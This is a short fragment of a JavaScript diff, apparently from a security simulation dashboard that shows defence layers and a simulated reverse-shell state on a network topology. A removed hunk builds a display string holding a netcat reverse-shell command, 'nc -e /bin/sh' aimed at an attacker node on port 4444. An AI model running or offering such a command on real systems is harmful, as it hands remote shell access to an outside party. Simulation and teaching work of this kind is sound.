+          if (cfg.id === 'l1' && (s.blocked_by === 'L2_OS_KERNEL_SHIELD' || s.last_tag === 'FD_EXHAUSTION')) {
+            return false;
+          }
+        }
+        return true;
+      });
       if (matchedKc) {
         derivedState = matchedKc.state;
         if (matchedKc.blocked_by) blockedBy = matchedKc.blocked_by.split('_')[0];
@@ -3125,10 +3224,6 @@ function applyNodesToTopology(nodes) {
     if (el && state.nodes[key]) {
       el.textContent = state.nodes[key];
     }
-  }
-  const revCmdEl = document.getElementById('revshell-cmd-value');
-  if (revCmdEl && !state.osL7State.reverse_shell.active && state.nodes.attacker) {
-    revCmdEl.textContent = `nc -e /bin/sh ${state.nodes.attacker} 4444`;
   }
   if (!state.osL7State.reverse_shell.active) {
     const serverStatus = document.getElementById('server-status');
